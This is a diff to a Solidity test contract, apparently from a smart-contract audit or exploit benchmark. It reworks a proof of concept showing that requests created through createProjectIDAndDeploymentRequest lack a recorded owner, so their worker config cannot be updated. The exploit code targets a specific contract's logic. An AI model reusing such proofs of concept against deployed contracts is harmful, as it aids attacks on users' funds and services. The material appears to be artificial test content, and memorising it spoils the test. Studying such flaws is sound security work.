@@ -4,42 +4,69 @@ import "./ExhibitHarness.sol";
 import "../MockERC20.sol";
 
 contract Exploit_293_L11_r1 is ExhibitHarness {
-    address internal constant WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
-    address internal constant USER = address(0xCAFE);
-    address internal constant ATTACKER = address(0xB0B);
+    address internal constant WORKER = address(0xBEEF);
+    address internal constant USER1 = address(0x1111);
+    address internal constant ATTACKER = address(0xA77AC);
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _attacker(ATTACKER);
+        _victim(USER1);
+        _protocol(address(blueprint));
 
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100e18);
 
-        bytes4 sel = bytes4(keccak256("updateWorkerDeploymentConfig(address,bytes32,bytes32,string)"));
-
-        // Control: request created via createAgentWithToken records deploymentOwners
-        bytes32 pidA = bytes32(uint256(0xA1));
-        vm.prank(USER);
-        bytes32 ridA = blueprint.createAgentWithToken(pidA, "propA", WORKER, "urlA", address(mockToken));
-
-        bytes memory dataA = abi.encodeWithSelector(sel, address(mockToken), pidA, ridA, "cfgA");
-        vm.prank(USER);
-        bool okBefore = _probe("updateConfig", address(blueprint), dataA);
-        assertTrue(okBefore, "control update should succeed");
-
-        // Attack: create request via createProjectIDAndDeploymentRequest (owner unset)
-        bytes32 pidB = bytes32(uint256(0xB2));
+        mockToken.mint(USER1, 1000e18);
+        mockToken.mint(ATTACKER, 1000e18);
+        vm.prank(USER1);
+        mockToken.approve(address(blueprint), type(uint256).max);
         vm.prank(ATTACKER);
-        bytes32 ridB = blueprint.createProjectIDAndDeploymentRequest(pidB, "propB", "urlB");
+        mockToken.approve(address(blueprint), type(uint256).max);
 
-        // Worker picks up the request so update is otherwise permitted
+        // Probe 1: normal path sets deploymentOwners, update succeeds
+        bytes32 p1 = bytes32(uint256(0x1001));
+        vm.prank(USER1);
+        bytes32 req1 = blueprint.createAgentWithToken(p1, "proposal1", address(0), "url1", address(mockToken));
         vm.prank(WORKER);
-        blueprint.submitDeploymentRequest(pidB, ridB);
+        blueprint.submitDeploymentRequest(p1, req1);
 
-        bytes memory dataB = abi.encodeWithSelector(sel, address(mockToken), pidB, ridB, "cfgB");
+        vm.prank(USER1);
+        bool okBefore = _probe(
+            "updateConfig",
+            address(blueprint),
+            abi.encodeWithSelector(
+                BlueprintCore.updateWorkerDeploymentConfig.selector,
+                address(mockToken),
+                p1,
+                req1,
+                "cfg1"
+            )
+        );
+
+        // Attack: direct deployment request path does not set deploymentOwners
+        bytes32 p2 = bytes32(uint256(0x2002));
         vm.prank(ATTACKER);
-        bool okAfter = _probe("updateConfig", address(blueprint), dataB);
-        assertFalse(okAfter, "vulnerable: update should fail due to unset deploymentOwners");
+        bytes32 req2 = blueprint.createProjectIDAndDeploymentRequest(p2, "proposal2", "url2");
+        vm.prank(WORKER);
+        blueprint.submitDeploymentRequest(p2, req2);
+
+        // Probe 2: fresh request created via vulnerable path cannot be updated
+        vm.prank(ATTACKER);
+        bool okAfter = _probe(
+            "updateConfig",
+            address(blueprint),
+            abi.encodeWithSelector(
+                BlueprintCore.updateWorkerDeploymentConfig.selector,
+                address(mockToken),
+                p2,
+                req2,
+                "cfg2"
+            )
+        );
+
+        assertTrue(okBefore, "baseline update should succeed");
+        assertFalse(okAfter, "update on direct-created request should revert");
     }
 }
